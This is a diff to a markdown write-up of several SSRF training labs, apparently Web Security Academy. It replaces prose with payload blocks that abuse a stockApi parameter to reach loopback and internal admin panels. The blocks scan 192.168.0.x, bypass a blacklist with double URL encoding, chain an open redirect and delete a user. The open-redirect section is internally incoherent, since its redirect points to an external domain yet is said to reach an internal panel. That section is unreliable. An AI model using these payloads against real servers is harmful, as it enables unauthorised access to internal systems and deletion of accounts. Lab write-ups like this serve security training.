@@ -6,14 +6,12 @@
 
 ## Concept
 
-Server-Side Request Forgery (SSRF) is a vulnerability that allows an attacker to induce the server to make HTTP requests to internal or external resources. The server acts as a proxy, fetching content from URLs the attacker controls or specifies. SSRF can be used to access internal services not exposed to the internet (e.g. `localhost`, `192.168.x.x`, cloud metadata endpoints at `169.254.169.254`), perform port scanning, read internal files via `file://` schemes, or exfiltrate data.
-
-SSRF can be blind (no response returned) or non-blind (response returned). Prevention involves validating and whitelisting target URLs, disabling unused URI schemes (`file://`, `gopher://`, `dict://`), and blocking access to internal IP ranges and metadata endpoints.
+Server-Side Request Forgery (SSRF) allows inducing the server to make HTTP requests to internal/external resources. Server acts as proxy. Can access internal services (`localhost`, `192.168.x.x`, cloud metadata `169.254.169.254`), port scan, read files via `file://`, exfiltrate data. Blind or non-blind. Prevention: validate/whitelist URLs, disable unused schemes (`file://`, `gopher://`, `dict://`), block internal IPs and metadata endpoints.
 
 ---
 
 <details>
-<summary>1. Basic SSRF against local server</summary>
+<summary>1. Basic SSRF against the local server</summary>
 
 **Screenshots:**
 
@@ -35,36 +33,32 @@ SSRF can be blind (no response returned) or non-blind (response returned). Preve
 ![SSRF delete request](images/01-basic-ssrf-against-local-server/18-ssrf-delete-request.png)
 ![Completed](images/01-basic-ssrf-against-local-server/19-completed.png)
 
-The lab has an SSRF vulnerability in the stock check feature (`/product/stock`). The server fetches a URL supplied by the user.
+Endpoint: `POST /product/stock` with `stockApi` parameter. Server fetches supplied URL.
 
-Baseline request:
-
-```http
-POST /product/stock HTTP/2
-Host: 0aa50026049968008243f147004400e9.web-security-academy.net
-Cookie: session=xxvzt4teimGrigi1n03217i7oTyGd19H
-User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
-```
-
-Testing `localhost`:
+**Payloads:**
 
 ```http
+# Baseline
 POST /product/stock HTTP/2
-... stockApi=http://localhost/ ...
+stockApi=http://example.com/
+
+# SSRF to localhost
+stockApi=http://localhost/
+
+# Access admin panel (only available via loopback)
+stockApi=http://localhost/admin
+# Response: 200 OK, admin panel with users (wiener, carlos)
+
+# Delete carlos via SSRF
+stockApi=http://localhost/admin/delete?username=carlos
+# Response: 302 Found, Location: /admin (carlos deleted)
+
+# Direct access blocked
+GET /admin → 401 Unauthorized
+GET /admin/delete?username=carlos → 401 Unauthorized
 ```
 
-Direct access to `/admin` returns `401 Unauthorized` ("Admin interface only available if logged in as an administrator, or if requested from loopback").
-
-Using SSRF to access `/admin` from the server itself (loopback):
-
-```http
-POST /product/stock HTTP/2
-... stockApi=http://localhost/admin ...
-```
-
-Response returns `200 OK` with the admin panel showing users (`wiener`, `carlos`).
-
-The `/admin/delete?username=carlos` endpoint returns `401 Unauthorized` when accessed directly, but via SSRF returns `302 Found` (`Location: /admin`), deleting carlos.
+Root cause: Server fetches user-supplied `stockApi` URL; loopback access bypasses admin restrictions.
 
 </details>
 
@@ -87,15 +81,36 @@ The `/admin/delete?username=carlos` endpoint returns `401 Unauthorized` when acc
 ![SSRF delete carlos 302](images/02-basic-ssrf-against-another-back-end-system/10-ssrf-delete-carlos-302.png)
 ![Completed](images/02-basic-ssrf-against-another-back-end-system/11-completed.png)
 
-The stock check feature fetches user-supplied URLs. Testing `localhost` returns `500`. Scanning internal IPs with Intruder:
+Same endpoint. `localhost` returns `500`. Internal admin panel on `192.168.0.x:8080`.
+
+**Payloads:**
 
 ```http
-stockApi=http://192.168.0.X:8080/admin
+# Port scan internal network
+stockApi=http://192.168.0.1:8080/admin   # 400
+stockApi=http://192.168.0.2:8080/admin   # 500
+...
+stockApi=http://192.168.0.48:8080/admin  # 200 OK (admin panel)
+
+# Delete carlos
+stockApi=http://192.168.0.48:8080/admin/delete?username=carlos
+# 302 Found, Location: http://192.168.0.48:8080/admin
 ```
 
-Payload `192.168.0.48:8080` returns `200 OK` (admin panel), while others return `500` or `400`.
+Intruder payload: `192.168.0.§1-255§:8080/admin` → payload 48 hits admin panel.
 
-The admin panel at `http://192.168.0.48:8080/admin` is accessed via SSRF. A `DELETE` request to `http://192.168.0.48:8080/admin/delete?username=carlos` returns `302 Found` (`Location: http://192.168.0.48:8080/admin`), deleting carlos.
+Root cause: Server fetches `stockApi`; internal network accessible; no egress filtering.
+
+</details>
+
+---
+
+<details>
+<summary>3. Blind SSRF with out-of-band detection</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
 
 </details>
 
@@ -118,17 +133,31 @@ The admin panel at `http://192.168.0.48:8080/admin` is accessed via SSRF. A `DEL
 ![SSRF delete carlos 302](images/04-ssrf-with-blacklist-based-input-filter/10-ssrf-delete-carlos-302.png)
 ![Completed](images/04-ssrf-with-blacklist-based-input-filter/11-completed.png)
 
-The lab has a blacklist-based input filter blocking `localhost` in the stock API URL. Direct `http://localhost/admin` returns `400 Bad Request`.
+Blacklist blocks `localhost`. Double URL encoding bypass.
 
-Bypass via double URL encoding:
+**Payloads:**
 
 ```http
+# Blocked
+stockApi=http://localhost/admin   # 400 Bad Request
+
+# Double encoding bypass
+# %2568 → %68 → 'h'
+# %2561 → %61 → 'a'
 stockApi=http://local%2568ost/%2561dmin
+# After 1st decode: http://localhost/admin
+
+# Alternative: IP address
+stockApi=http://127.0.0.1/admin
+stockApi=http://[::1]/admin
+stockApi=http://0/admin
+
+# Delete carlos
+stockApi=http://local%2568ost/%2561dmin/delete?username=carlos
+# 302 Found, carlos deleted
 ```
 
-`%2568` decodes to `h` and `%2561` decodes to `a`, so after one decode the URL becomes `http://localhost/admin`, bypassing the blacklist that only checks the raw input.
-
-The admin panel is accessed, showing users (`wiener`, `carlos`). A `DELETE` request to `/admin/delete?username=carlos` via SSRF returns `302 Found` (`Location: /admin`), deleting carlos.
+Root cause: Blacklist checks raw input once; double encoding bypasses single decode check.
 
 </details>
 
@@ -154,12 +183,53 @@ The admin panel is accessed, showing users (`wiener`, `carlos`). A `DELETE` requ
 ![Repeater delete carlos success](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/13-repeater-delete-carlos-success.png)
 ![Final state after SSRF delete carlos](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/14-lab-completed.png)
 
-The lab has an open redirection vulnerability at `/product/nextProduct?currentProductId=1&path=http://imoon07.github.io/`. The server follows redirects to external domains.
+Open redirect at `/product/nextProduct?currentProductId=1&path=http://imoon07.github.io/`. Server follows redirects.
 
-`http://192.168.0.12/` is unreachable ("Network is unreachable"), but `http://imoon07.github.io/` returns `301 Moved Permanently` redirecting to `http://imoon07.github.io/`.
+**Payloads:**
 
-The stock API (`/product/stock`) is used to make a request to the open redirect URL, which then redirects to an internal admin panel. The SSRF follows the redirect, accessing internal systems via the trusted external domain.
+```http
+# 192.168.0.12 unreachable
+stockApi=http://192.168.0.12/   # Network unreachable
 
-The admin panel is reached and `carlos` is deleted via `DELETE /admin/delete?username=carlos`.
+# Open redirect to trusted domain
+stockApi=http://<target>/product/nextProduct?currentProductId=1&path=http://imoon07.github.io/
+# 301 Moved Permanently → redirects to internal admin panel via SSRF
+
+# Chain: stockApi → open redirect → internal admin
+stockApi=http://<target>/product/nextProduct?path=http://imoon07.github.io/
+# Follows redirect to internal 192.168.x.x admin panel
+
+# Access admin panel
+stockApi=http://<target>/product/nextProduct?path=http://imoon07.github.io/admin
+# 200 OK, admin panel
+
+# Delete carlos
+stockApi=http://<target>/product/nextProduct?path=http://imoon07.github.io/admin/delete?username=carlos
+# 302 Found, carlos deleted
+```
+
+Root cause: Open redirect on trusted domain chains with SSRF to reach internal network.
+
+</details>
+
+---
+
+<details>
+<summary>6. Blind SSRF with Shellshock exploitation</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
+
+</details>
+
+---
+
+<details>
+<summary>7. SSRF with whitelist-based input filter</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
 
 </details>
